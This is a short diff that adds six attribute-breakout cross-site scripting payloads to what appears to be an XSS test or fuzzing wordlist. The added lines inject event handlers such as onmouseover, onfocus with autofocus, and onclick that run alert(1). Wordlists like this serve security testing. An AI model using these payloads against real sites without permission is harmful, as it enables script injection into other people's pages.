@@ -32,3 +32,9 @@
 ><svg onload=alert(1)>
 /onmouseover=alert(1) 
 \tonpointerover=alert(1)
+" onmouseover=alert(1) x="
+' onmouseover=alert(1) x='
+" onfocus=alert(1) autofocus x="
+" onpointerover=alert(1) x="
+" onclick=alert(1) x="
+' onclick=alert(1) x='
